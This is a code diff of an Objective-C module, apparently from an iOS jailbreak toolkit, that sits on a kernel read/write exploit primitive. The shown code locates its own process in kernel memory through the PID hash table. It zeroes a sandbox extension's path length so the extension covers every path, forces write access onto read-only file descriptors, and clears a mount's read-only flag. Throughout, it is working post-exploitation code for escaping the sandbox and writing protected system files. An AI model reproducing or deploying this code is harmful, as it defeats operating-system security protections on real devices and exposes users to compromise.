@@ -3,16 +3,17 @@
 //  FacetKRWFile.m
 //  VFS/sandbox primitives on top of the Terminus KRW engine.
 //
-//  Kernel field offsets and 24A446 (iPhone19,2 / iPhone19,7) data globals are
-//  from the Terminus RemoteCall offset table. Sandbox-extension patch geometry
-//  follows lara's SBX/VFS work (AGPL-3.0), rewritten against Terminus's pointer
-//  canonicalization and read/write API.
+//  All kernel globals, KASLR, ANE carrier selection and MTE pointer handling
+//  come from the vendored upstream Terminus runtime. This file only carries
+//  the iOS 27 proc/fileglob/vnode/sandbox ABI field offsets used by Facet's
+//  file layer and validates every chain with live kernel reads.
 //
 
 #import "FacetKRWFile.h"
-#import "FacetDynamicOffsets.h"
 #import "krw.h"
-#import "target_profile.h"
+#import "krw_private.h"
+#import "krw_api_internal.h"
+#import "krw_internal.h"
 
 #include <errno.h>
 #include <fcntl.h>
@@ -39,16 +40,20 @@ extern char *sandbox_extension_issue_file(const char *extension_class,
 extern int64_t sandbox_extension_consume(const char *token);
 extern int sandbox_extension_release(int64_t handle);
 
-// Exact 24A446 layout from Terminus.
-static const uint64_t kAllProcStatic = 0xfffffe000b7c8840ULL;
-static const uint32_t kProcListNext = 0x0;
+// iOS 27 kernel ABI field offsets. No device-specific kernel address is
+// stored here: Terminus derives the runtime globals from the exact kernelcache
+// and exposes the live PID-hash descriptor for process lookup.
 static const uint32_t kProcRO = 0x18;
-static const uint32_t kProcROUcred = 0x30;
 static const uint32_t kProcPID = 0x60;
-static const uint32_t kProcTask = 0x768;
-static const uint32_t kTaskMap = 0x28;
+static const uint32_t kProcPIDHashLink = 0xa0;
+static const uint32_t kProcROTask = 0x8;
+static const uint32_t kProcFdArray = 0xf8;
+static const uint32_t kTaskThreads = 0x50;
+static const uint32_t kThreadROOwner = 0x00;
+static const uint32_t kThreadROProc = 0x18;
+static const uint32_t kThreadROTask = 0x28;
 
-// lara SBX geometry. The proc/ucred fields above override its older offsets.
+// Sandbox extension set geometry (xnu 13432 / iOS 27).
 static const uint32_t kUcredCrLabel = 0x78;
 static const uint32_t kLabelSandbox = 0x10;
 static const uint32_t kSandboxExtSet = 0x10;
@@ -68,25 +73,6 @@ static const uint32_t kClassNodeExtensions = 0x08;
 static const unsigned kSandboxClassBuckets = 9;
 static const unsigned kSandboxSearchLimit = 4096;
 
-// lara VFS geometry.
-#define kPageSize 0x4000ULL
-// iOS 27.0.1 (24A446) target layout verified from vm_map_protect,
-// vm_map_region_recurse_64 and vm_map_entry_setup_symmetric_cow.
-#define kVMMapHeader 0x00
-#define kVMHeaderFirst 0x00
-#define kVMHeaderNEntries 0x28
-#define kVMHeaderPageShift 0x2c
-#define kVMMapLock 0x30
-#define kVMMapPmap 0x58
-#define kVMEntryNext 0x08
-#define kVMEntryStart 0x10
-#define kVMEntryEnd 0x18
-#define kVMEntryFlags 0x38
-#define kVMProtShift 4
-#define kVMProtMask 0x70ULL
-#define kVMMaxProtShift 8
-#define kVMMaxProtMask 0xF00ULL
-
 // Terminus Duo pointer encoding. Classic 39-bit targets (including H17) are
 // selected from the running kernel base rather than rejected by Duo-only
 // heap range checks.
@@ -103,11 +89,6 @@ static BOOL gPrepared;
 static BOOL gEscaped;
 static uint64_t gOurProc;
 static uint64_t gOurTask;
-static uint64_t gTaskMapAddress;
-static uint32_t gProcTaskOffset = kProcTask;
-static uint64_t gCachedDynamicAllProc = 0;
-static uint32_t gCachedDynamicProcTask = 0;
-static NSLock *gDynamicCacheLock = nil;
 
 static void FacetLog(NSString *format, ...) __attribute__((format(NSString, 1, 2)));
 // Every step is also appended to a durable on-disk log: when the kernel
@@ -233,16 +214,6 @@ static BOOL FacetKRead(uint64_t address, void *buffer, size_t size) {
     return YES;
 }
 
-static BOOL FacetKWrite(uint64_t address, const void *buffer, size_t size) {
-    int status = krw_kwritebuf(address, buffer, size);
-    if (status != 0) {
-        FacetSetError(@"kernel write 0x%llx size %zu failed (%d): %@",
-                      (unsigned long long)address, size, status, krw_last_error());
-        return NO;
-    }
-    return YES;
-}
-
 static BOOL FacetRead64Raw(uint64_t address, uint64_t *out) {
     uint64_t value = 0;
     if (!FacetKRead(address, &value, sizeof(value))) return NO;
@@ -270,36 +241,8 @@ static BOOL FacetReadPointer(uint64_t address, uint64_t *out) {
     return YES;
 }
 
-static NSString *FacetSysctlString(const char *name) {
-    size_t size = 0;
-    if (sysctlbyname(name, NULL, &size, NULL, 0) != 0 || size < 2) return @"";
-    char *buffer = calloc(1, size);
-    if (!buffer) return @"";
-    NSString *value = @"";
-    if (sysctlbyname(name, buffer, &size, NULL, 0) == 0) {
-        value = [NSString stringWithUTF8String:buffer] ?: @"";
-    }
-    free(buffer);
-    return value;
-}
-
-static BOOL FacetCurrentTargetIsSupported(void) {
-    NSString *machine = FacetSysctlString("hw.machine");
-    NSString *build = FacetSysctlString("kern.osversion");
-    const KRWTargetProfile *profile = KRWTargetProfileFind(machine, build);
-    if (!profile) {
-        FacetSetError(@"unsupported target %@/%@ (no dynamic or validated profile)", machine, build);
-        return NO;
-    }
-    return YES;
-}
-
 static BOOL FacetUsesSocketCarrier(void) {
-    const KRWTargetProfile *profile = KRWTargetProfileFind(
-        FacetSysctlString("hw.machine"), FacetSysctlString("kern.osversion"));
-    if (!profile) return NO;
-    return !strcmp(profile->identifier, "ipad16,1-24B156") ||
-        !strcmp(profile->identifier, "iphone12,8-24B156");
+    return krw_uses_socket_carrier() ? YES : NO;
 }
 
 static int FacetKMax64(uint64_t address, uint64_t value) {
@@ -311,144 +254,93 @@ static int FacetKMax64(uint64_t address, uint64_t value) {
         : krw_kmax64(address, value);
 }
 
-static uint64_t FacetCachedDynamicAllProc(void) {
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{ gDynamicCacheLock = [NSLock new]; });
-    [gDynamicCacheLock lock];
-    uint64_t value = gCachedDynamicAllProc;
-    [gDynamicCacheLock unlock];
-    return value;
+static uint32_t FacetPIDHash(uint32_t pid) {
+    pid ^= pid >> 16;
+    pid *= 0x7feb352dU;
+    pid ^= pid >> 15;
+    pid *= 0x846ca68bU;
+    pid ^= pid >> 16;
+    return pid;
 }
 
-static uint64_t FacetAllProcAddress(void) {
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{ gDynamicCacheLock = [NSLock new]; });
-    [gDynamicCacheLock lock];
-    if (gCachedDynamicAllProc) {
-        uint64_t cached = gCachedDynamicAllProc;
-        [gDynamicCacheLock unlock];
-        return cached;
-    }
-    [gDynamicCacheLock unlock];
-    // Resolve from the exact cache downloaded by Terminus. The current target
-    // retains its old fallback; every other target must prove its own dynamic
-    // address and proc-layout fingerprint instead of borrowing 24A446.
-    NSString *machine = FacetSysctlString("hw.machine");
-    NSString *build = FacetSysctlString("kern.osversion");
-    const KRWTargetProfile *profile = KRWTargetProfileFind(machine, build);
-    if (profile && profile->allproc && profile->allproc >= 0xfffffe0000000000ULL) {
-        [gDynamicCacheLock lock];
-        gCachedDynamicAllProc = profile->allproc;
-        gCachedDynamicProcTask = profile->procTaskOffset;
-        if (profile->procTaskOffset >= 0x100) gProcTaskOffset = profile->procTaskOffset;
-        [gDynamicCacheLock unlock];
-        FacetLog(@"allproc source=dynamic-profile value=0x%llx", profile->allproc);
-        return profile->allproc;
-    }
-    NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-    NSString *caches = NSSearchPathForDirectoriesInDomains(NSCachesDirectory, NSUserDomainMask, YES).firstObject;
-    NSString *cacheName = profile ? [NSString stringWithFormat:@"kernelcache.%s.im4p", profile->identifier] : nil;
-    NSString *cachedPath = cacheName ? [caches stringByAppendingPathComponent:[@"Kernelcaches" stringByAppendingPathComponent:cacheName]] : nil;
-    NSString *documentPath = [docs stringByAppendingPathComponent:@"kernelcache"];
-    NSMutableArray<NSString *> *paths = [NSMutableArray array];
-    if (cachedPath) [paths addObject:cachedPath];
-    [paths addObject:documentPath];
-    for (NSString *path in paths) {
-        if (![[NSFileManager defaultManager] fileExistsAtPath:path]) continue;
-        NSError *error = nil;
-        NSDictionary *result = FacetXPFEvaluateKernelcache(path, &error);
-        uint64_t allproc = [result[@"allproc"] unsignedLongLongValue];
-        uint64_t procSize = [result[@"procStructSize"] unsignedLongLongValue];
-        if (allproc && procSize >= 0x100 && procSize <= 0x2000 && !(procSize & 7)) {
-            [gDynamicCacheLock lock];
-            gCachedDynamicAllProc = allproc;
-            gCachedDynamicProcTask = (uint32_t)procSize;
-            gProcTaskOffset = (uint32_t)procSize;
-            [gDynamicCacheLock unlock];
-            FacetLog(@"allproc source=XPF value=0x%llx proc/task offset=0x%llx path=%@",
-                     allproc, procSize, path);
-            return allproc;
-        }
-        FacetLog(@"allproc XPF unavailable: %@ procSize=0x%llx path=%@",
-                 error.localizedDescription ?: result[@"dictionaryError"] ?: @"missing item",
-                 procSize, path);
-    }
-    BOOL fallbackAllowed = [build isEqualToString:@"24A446"] &&
-        ([machine isEqualToString:@"iPhone19,7"] || [machine isEqualToString:@"iPhone19,2"]);
-    if (fallbackAllowed) {
-        [gDynamicCacheLock lock];
-        gCachedDynamicAllProc = kAllProcStatic;
-        gCachedDynamicProcTask = kProcTask;
-        gProcTaskOffset = kProcTask;
-        [gDynamicCacheLock unlock];
-        FacetLog(@"allproc source=fallback value=0x%llx", kAllProcStatic);
-        return kAllProcStatic;
-    }
-    FacetSetError(@"dynamic allproc/proc layout unavailable for %@/%@", machine, build);
-    return 0;
-}
 static BOOL FacetFindSelfProc(void) {
-    KRWInfo info = krw_info();
-    uint64_t raw = 0;
-    uint64_t allproc = FacetAllProcAddress();
-    if (!allproc) return NO;
-    if (!FacetRead64Raw(allproc + info.kernelSlide, &raw)) return NO;
-    uint64_t proc = FacetPointerForAccess(raw);
-    pid_t selfPID = getpid();
-    for (unsigned index = 0; index < 4096 && FacetIsHeapPointer(proc); index++) {
+    uint64_t descriptor = 0;
+    if (krw_pid_hash_descriptor(&descriptor) != KRWStatusOK || !descriptor) {
+        FacetSetError(@"Terminus PID-hash descriptor unavailable: %@",
+                      krw_last_error());
+        return NO;
+    }
+    unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
+    uint64_t mask = shift >= 32 && shift <= 63 ? UINT64_MAX >> shift : 0;
+    if (!mask || mask < 7 || mask > UINT32_MAX ||
+        (mask & (mask + 1)) != 0) {
+        FacetSetError(@"Terminus PID-hash descriptor has an invalid mask (shift=%u)",
+                      shift);
+        return NO;
+    }
+    uint64_t table = FacetPointerForAccess(descriptor);
+    if (!FacetIsHeapPointer(table)) {
+        FacetSetError(@"PID-hash table 0x%llx is outside the kernel heap",
+                      (unsigned long long)table);
+        return NO;
+    }
+    uint32_t selfPID = (uint32_t)getpid();
+    uint64_t index = FacetPIDHash(selfPID) & (uint32_t)mask;
+    uint64_t rawLink = 0;
+    if (!FacetRead64Raw(table + index * sizeof(uint64_t), &rawLink)) return NO;
+    for (unsigned chain = 0; chain < 24 && rawLink; chain++) {
+        uint64_t link = FacetPointerForAccess(rawLink);
+        if (!FacetIsHeapPointer(link) || link < kProcPIDHashLink) break;
+        uint64_t proc = link - kProcPIDHashLink;
         uint32_t pid = 0;
         if (!FacetRead32(proc + kProcPID, &pid)) return NO;
-        if ((pid_t)pid == selfPID) {
+        if (pid == selfPID) {
+            uint64_t procRO = 0, task = 0;
+            if (!FacetReadPointer(proc + kProcRO, &procRO) ||
+                !FacetReadPointer(procRO + kProcROTask, &task) ||
+                !FacetIsHeapPointer(task)) {
+                FacetSetError(@"live proc_ro/task relationship did not resolve for proc 0x%llx",
+                              (unsigned long long)proc);
+                return NO;
+            }
             gOurProc = proc;
-            gOurTask = proc + gProcTaskOffset;
+            gOurTask = task;
+            FacetLog(@"PID-hash proc=0x%llx proc_ro=0x%llx task=0x%llx pid=%u",
+                     (unsigned long long)proc, (unsigned long long)procRO,
+                     (unsigned long long)task, selfPID);
             return YES;
         }
-        if (!FacetRead64Raw(proc + kProcListNext, &raw)) return NO;
-        if (!raw) break;
-        proc = FacetPointerForAccess(raw);
+        if (!FacetRead64Raw(link, &rawLink)) return NO;
     }
-    FacetSetError(@"PID %d not found in allproc", selfPID);
+    FacetSetError(@"PID %u not found in Terminus PID-hash table", selfPID);
     return NO;
 }
 
-static BOOL FacetTryRead64(uint64_t address, uint64_t *out);
-
 static void FacetValidateTaskChain(void) {
-    uint64_t firstThread = 0, tro = 0, owner = 0, troTask = 0;
-    uint64_t troProcRaw = 0;
-    if (!FacetReadPointer(gOurTask + 0x50, &firstThread)) {
+    uint64_t firstThread = 0;
+    if (!FacetReadPointer(gOurTask + kTaskThreads, &firstThread)) {
         FacetLog(@"task validation: first thread unavailable");
         return;
     }
-    // Cyanide's exact iPhone18,x/24A446 table places thread_t_ro at 0x420;
-    // retain the Duo 0x428 diagnostic layout for other targets.
-    NSString *machine = FacetSysctlString("hw.machine");
-    NSString *build = FacetSysctlString("kern.osversion");
-    uint32_t threadROOffset = [machine hasPrefix:@"iPhone18,"] &&
-        [build isEqualToString:@"24A446"] ? 0x420 : 0x428;
-    if (!FacetReadPointer(firstThread + threadROOffset, &tro)) {
-        FacetLog(@"task validation: thread_ro unavailable");
+    for (uint32_t troOffset = 0x408; troOffset <= 0x428; troOffset += 8) {
+        uint64_t tro = 0, owner = 0, troTask = 0, troProc = 0;
+        if (!FacetReadPointer(firstThread + troOffset, &tro)) continue;
+        if (!FacetReadPointer(tro + kThreadROOwner, &owner) ||
+            owner != firstThread) continue;
+        if (!FacetReadPointer(tro + kThreadROTask, &troTask) ||
+            troTask != gOurTask) continue;
+        if (!FacetReadPointer(tro + kThreadROProc, &troProc) ||
+            troProc != gOurProc) continue;
+        FacetLog(@"task validation: task=0x%llx thread=0x%llx tro=0x%llx t_tro=0x%x owner/task/proc match",
+                 (unsigned long long)gOurTask,
+                 (unsigned long long)firstThread,
+                 (unsigned long long)tro, troOffset);
         return;
     }
-    BOOL haveOwner = FacetReadPointer(tro + 0x00, &owner);
-    BOOL haveTask = FacetReadPointer(tro + 0x28, &troTask);
-    BOOL haveProcRaw = FacetRead64Raw(tro + 0x18, &troProcRaw);
-    uint64_t troProc = FacetPointerForAccess(troProcRaw);
-    FacetLog(@"task validation: task=0x%llx thread=0x%llx tro=0x%llx ownerMatch=%d taskMatch=%d procMatch=%d troTask=0x%llx troProc=0x%llx",
-             (unsigned long long)gOurTask, (unsigned long long)firstThread,
-             (unsigned long long)tro,
-             haveOwner && owner == firstThread,
-             haveTask && troTask == gOurTask,
-             haveProcRaw && troProc == gOurProc,
-             (unsigned long long)(haveTask ? troTask : 0),
-             (unsigned long long)(haveProcRaw ? troProc : 0));
-}
-
-static BOOL FacetTryRead64(uint64_t address, uint64_t *out) {
-    uint64_t value = 0;
-    if (krw_kreadbuf(address, &value, sizeof(value)) != 0) return NO;
-    *out = value;
-    return YES;
+    FacetLog(@"task validation: no matching thread_ro for task=0x%llx thread=0x%llx proc=0x%llx",
+             (unsigned long long)gOurTask,
+             (unsigned long long)firstThread,
+             (unsigned long long)gOurProc);
 }
 
 // Decode a kernel data pointer carrying a PAC signature/MTE tag. This mirrors
@@ -494,18 +386,12 @@ static BOOL FacetSandboxReadPath(uint64_t extension, const char *wantedPath,
     return memcmp(stored, wantedPath, wantedLength) == 0;
 }
 
-// Terminus's zero carrier is a kernel gadget whose loadModelData returns
-// before the mapped store lands (Terminus itself waits 1200 ms after the
-// composed exact write). Issuing the next KRW model inside that window
-// overwrites the fake context the gadget restores x29 from, and the store
-// lands on a stale pointer. Always settle before touching KRW again.
-static const useconds_t kKRWWriteSettleMicros = 1500000;
-
-static int FacetKZero64Settled(uint64_t address) {
-    int status = krw_kzero64(address);
-    if (status != KRWStatusOK) return status;
-    usleep(kKRWWriteSettleMicros);
-    return KRWStatusOK;
+// Terminus's public buffer writer performs the carrier-specific exact
+// sequence, readback and rollback internally. A zero store is simply an
+// eight-byte buffer write.
+static int FacetKZero64(uint64_t address) {
+    uint64_t zero = 0;
+    return krw_kwritebuf(address, &zero, sizeof(zero));
 }
 
 // Find the consumed extension for our own container inside the process's
@@ -638,17 +524,18 @@ FacetKRWIssueSandboxTokens(NSArray<NSString *> *paths,
             }
 
             // Clearing the path length makes this extension a prefix of every
-            // path. Use the zero carrier only; no non-zero heap write is made.
+            // path. The carrier writes exactly these eight bytes and restores
+            // the original word if readback fails.
             FacetLog(@"clearing own extension path length at 0x%llx",
                      (unsigned long long)(extension + kExtPathLength));
-            int zeroStatus = FacetKZero64Settled(extension + kExtPathLength);
+            int zeroStatus = FacetKZero64(extension + kExtPathLength);
             if (zeroStatus != KRWStatusOK) {
                 error = [NSString stringWithFormat:
                     @"extension length clear failed: %@", krw_last_error()];
                 if (failure) *failure = error;
                 return nil;
             }
-            FacetLog(@"zero settled; reading back path length");
+            FacetLog(@"reading back cleared extension path length");
             uint64_t lengthAfter = ~0ULL;
             if (!FacetRead64Raw(extension + kExtPathLength, &lengthAfter) ||
                 lengthAfter != 0) {
@@ -691,7 +578,6 @@ FacetKRWIssueSandboxTokens(NSArray<NSString *> *paths,
             return tokens;
         } @finally {
             if (ownHandle >= 0) {
-                FacetKRWFileParkCarrier();
                 int released = sandbox_extension_release(ownHandle);
                 FacetLog(@"own sandbox extension released=%d", released == 0);
             }
@@ -699,24 +585,63 @@ FacetKRWIssueSandboxTokens(NSArray<NSString *> *paths,
     }
 }
 
-// The ANE carrier keeps dereferencing its last target from kernel context
-// after our call returns. If that object is freed later (a closed descriptor's
-// fileglob, a released sandbox extension) the next ANE user in any process
-// faults on the stale pointer. Re-point the carrier at the static all_proc
-// list head, which lives forever, before anything we touched can be freed.
-FOUNDATION_EXPORT void FacetKRWFileParkCarrier(void) {
-    KRWInfo info = krw_info();
-    if (info.kernelSlide == 0) return;
-    uint64_t allproc = FacetCachedDynamicAllProc();
-    if (!allproc) {
-        FacetLog(@"carrier park skipped: dynamic allproc not resolved yet");
-        return;
+// Real reversible read/write/restore proof in Terminus's runtime scratch.
+// The carrier-specific exact/readback/rollback logic stays inside Terminus.
+FOUNDATION_EXPORT int FacetKRWRunProbe(void) {
+    @autoreleasepool {
+        if (!krw_is_ready()) {
+            FacetSetError(@"Terminus KRW is not initialized");
+            return -1;
+        }
+        NSRecursiveLock *lock = KRWAPILock();
+        [lock lock];
+        @try {
+            KRWContext *context = KRWAPIContext();
+            uint64_t scratch = context ? context.reversibleScratchBase : 0;
+            if (!scratch) {
+                FacetSetError(@"Terminus reversible scratch is unavailable");
+                return -2;
+            }
+            uint64_t original = 0, pattern = 0, readback = 0, restored = 0;
+            if (krw_kreadbuf(scratch, &original, sizeof(original)) != KRWStatusOK) {
+                FacetSetError(@"probe scratch read failed: %@", krw_last_error());
+                return -3;
+            }
+            pattern = original ^ 0x5a5a5a5a5a5a5a5aULL;
+            if (pattern == original) pattern = ~original;
+            if (krw_kwritebuf(scratch, &pattern, sizeof(pattern)) != KRWStatusOK) {
+                FacetSetError(@"probe scratch write failed: %@", krw_last_error());
+                (void)krw_kwritebuf(scratch, &original, sizeof(original));
+                return -4;
+            }
+            if (krw_kreadbuf(scratch, &readback, sizeof(readback)) != KRWStatusOK ||
+                readback != pattern) {
+                FacetSetError(@"probe scratch readback 0x%llx expected 0x%llx",
+                              (unsigned long long)readback,
+                              (unsigned long long)pattern);
+                (void)krw_kwritebuf(scratch, &original, sizeof(original));
+                return -5;
+            }
+            if (krw_kwritebuf(scratch, &original, sizeof(original)) != KRWStatusOK) {
+                FacetSetError(@"probe scratch restore failed: %@", krw_last_error());
+                return -6;
+            }
+            if (krw_kreadbuf(scratch, &restored, sizeof(restored)) != KRWStatusOK ||
+                restored != original) {
+                FacetSetError(@"probe scratch restore readback 0x%llx expected 0x%llx",
+                              (unsigned long long)restored,
+                              (unsigned long long)original);
+                return -7;
+            }
+            gLastError = @"";
+            FacetLog(@"Terminus reversible probe PASS scratch=0x%llx original=0x%llx",
+                     (unsigned long long)scratch,
+                     (unsigned long long)original);
+            return KRWStatusOK;
+        } @finally {
+            [lock unlock];
+        }
     }
-    uint64_t sink = 0;
-    for (unsigned i = 0; i < 2; i++) {
-        if (krw_kreadbuf(allproc + info.kernelSlide, &sink, sizeof(sink)) != KRWStatusOK) break;
-    }
-    FacetLog(@"carrier parked on all_proc");
 }
 
 FOUNDATION_EXPORT void FacetKRWFileSetLogHandler(FacetKRWFileLogBlock handler) {
@@ -735,14 +660,10 @@ FOUNDATION_EXPORT int FacetKRWFilePrepare(void) {
             FacetSetError(@"Terminus KRW is not initialized");
             return -1;
         }
-        if (!FacetCurrentTargetIsSupported()) return -2;
-        if (!gBulkOpen) {
+        if (!gBulkOpen && !FacetUsesSocketCarrier()) {
             int status = krw_kread_bulk_session_begin();
             if (status == KRWStatusOK) {
                 gBulkOpen = YES;
-            } else if (status == KRWStatusInvalidArgument && FacetUsesSocketCarrier()) {
-                // Stable socket targets have no bulk session.
-                gBulkOpen = NO;
             } else {
                 FacetSetError(@"bulk-read session begin failed (%d): %@",
                               status, krw_last_error());
@@ -759,11 +680,11 @@ FOUNDATION_EXPORT int FacetKRWFilePrepare(void) {
             FacetKRWFileEnd();
             return -5;
         }
-        gTaskMapAddress = 0;
         gPrepared = YES;
-        FacetLog(@"prepared pid=%d proc=0x%llx task=0x%llx",
+        FacetLog(@"prepared pid=%d proc=0x%llx task=0x%llx carrier=%@",
                  getpid(), (unsigned long long)gOurProc,
-                 (unsigned long long)gOurTask);
+                 (unsigned long long)gOurTask,
+                 FacetUsesSocketCarrier() ? @"socket" : @"ane");
         return 0;
     }
 }
@@ -777,7 +698,7 @@ FOUNDATION_EXPORT int FacetKRWFilePrepare(void) {
 static BOOL FacetResolveFileglob(int fd, uint64_t *fileglobOut, uint64_t *headerOut) {
     uint64_t raw = 0, array = 0, fileproc = 0, fileglob = 0, header = 0;
     FacetLog(@"fg: reading fd array pointer (proc+0xf8)");
-    if (!FacetRead64Raw(gOurProc + 0xf8, &raw) ||
+    if (!FacetRead64Raw(gOurProc + kProcFdArray, &raw) ||
         !FacetIsHeapPointer(array = FacetPointerForAccess(raw))) {
         FacetSetError(@"proc+0xf8 is not a heap pointer (0x%llx)", (unsigned long long)raw);
         return NO;
@@ -815,13 +736,10 @@ static BOOL FacetResolveFileglob(int fd, uint64_t *fileglobOut, uint64_t *header
 static const uint32_t kVnodeVWritecount = 0xb0;
 static const uint32_t kVnodeVMount = 0xd8;
 static const uint32_t kFileglobFgData = 0x38;
-static const uint64_t kMntRdOnlyRootFs = 0x0000000000004001ULL;
-
 static BOOL FacetResolveVnode(uint64_t fileglob, uint64_t *vnodeOut);
 
 // Grant FWRITE to an already-open read-only descriptor. Permission (DAC) is
-// only checked at open; write(2) consults fg_flag. Only the max carrier is
-// used, which sets bits and never needs the zero carrier.
+// only checked at open; write(2) consults fg_flag.
 FOUNDATION_EXPORT int FacetKRWFileMakeDescriptorWritable(int fd) {
     @autoreleasepool {
         if (!gEscaped) {
@@ -855,16 +773,14 @@ FOUNDATION_EXPORT int FacetKRWFileMakeDescriptorWritable(int fd) {
                 FacetSetError(@"v_writecount bump failed (%d): %@", status, krw_last_error());
                 return -8;
             }
-            usleep(kKRWWriteSettleMicros);
         }
-        FacetLog(@"fg: setting FWRITE with max carrier");
+        FacetLog(@"fg: setting FWRITE");
         int status = FacetKMax64(fileglob + 0x10, 0x0000000100000003ULL);
-        FacetLog(@"fg: max carrier returned %d", status);
+        FacetLog(@"fg: FWRITE write returned %d", status);
         if (status != KRWStatusOK) {
             FacetSetError(@"fileglob FWRITE set failed (%d): %@", status, krw_last_error());
             return -6;
         }
-        usleep(kKRWWriteSettleMicros);
         uint64_t after = 0;
         if (!FacetRead64Raw(fileglob + 0x10, &after) ||
             (uint32_t)after != 3 || (uint32_t)(after >> 32) != 1) {
@@ -951,8 +867,6 @@ static BOOL FacetValidateFileLayout(void) {
     for (unsigned index = 0; index < 6; index++) {
         if (descriptors[index] >= 0) close(descriptors[index]);
     }
-    // Closed fileprocs/fileglobs must not remain the carrier's last target.
-    FacetKRWFileParkCarrier();
     if (ok) {
         FacetLog(@"file layout validated: fileglob=0x%llx vnode=0x%llx mount=0x%llx mnt_flag=0x%x",
                  fileglob, vnode, mount, flagOffset);
@@ -991,7 +905,6 @@ FOUNDATION_EXPORT int FacetKRWFileUnlockSystemDescriptor(int fd) {
                 FacetSetError(@"mnt_flag clear failed (%d): %@", status, krw_last_error());
                 return -6;
             }
-            usleep(kKRWWriteSettleMicros);
             gMountMadeWritable = mount;
         }
         gMountFlagOffset = flagOffset;
@@ -1003,33 +916,27 @@ FOUNDATION_EXPORT int FacetKRWFileUnlockSystemDescriptor(int fd) {
             FacetSetError(@"v_writecount word 0x%llx implausible", (unsigned long long)word);
             return -7;
         }
-        // The max carrier alone sets bit 0 (0 -> 1); the high half stays.
-        // No zero carrier here: after a zero store the gadget also reads
-        // target+0x100/+0x108 as an array, and on a vnode those are live
-        // pointers, which faults intermittently.
         uint64_t bumped = word | 1ULL;
         if (bumped == word) {
             FacetLog(@"sys: v_writecount already positive (0x%llx)", (unsigned long long)word);
         } else {
-            FacetLog(@"sys: v_writecount 0x%llx -> 0x%llx (max carrier)", (unsigned long long)word,
+            FacetLog(@"sys: v_writecount 0x%llx -> 0x%llx", (unsigned long long)word,
                      (unsigned long long)bumped);
             status = FacetKMax64(vnode + kVnodeVWritecount, bumped);
-            FacetLog(@"sys: writecount max write returned %d", status);
+            FacetLog(@"sys: writecount write returned %d", status);
             if (status != KRWStatusOK) {
                 FacetSetError(@"v_writecount bump failed (%d): %@", status, krw_last_error());
                 return -8;
             }
-            usleep(kKRWWriteSettleMicros);
         }
 
         // 3. FWRITE on the descriptor
         status = FacetKMax64(fileglob + 0x10, 0x0000000100000003ULL);
-        FacetLog(@"sys: FWRITE max carrier returned %d", status);
+        FacetLog(@"sys: FWRITE write returned %d", status);
         if (status != KRWStatusOK) {
             FacetSetError(@"FWRITE set failed (%d): %@", status, krw_last_error());
             return -9;
         }
-        usleep(kKRWWriteSettleMicros);
         uint64_t after = 0;
         if (!FacetRead64Raw(fileglob + 0x10, &after) || (uint32_t)after != 3) {
             FacetSetError(@"fileglob flag readback 0x%llx", (unsigned long long)after);
@@ -1094,7 +1001,6 @@ FOUNDATION_EXPORT int FacetKRWFileEscapeSandbox(void) {
 }
 
 FOUNDATION_EXPORT int FacetKRWFileEnd(void) {
-    FacetKRWFileParkCarrier();
     @autoreleasepool {
         int status = 0;
         if (gBulkOpen) {
@@ -1109,7 +1015,6 @@ FOUNDATION_EXPORT int FacetKRWFileEnd(void) {
         gEscaped = NO;
         gOurProc = 0;
         gOurTask = 0;
-        gTaskMapAddress = 0;
         return status == KRWStatusOK ? 0 : -1;
     }
 }
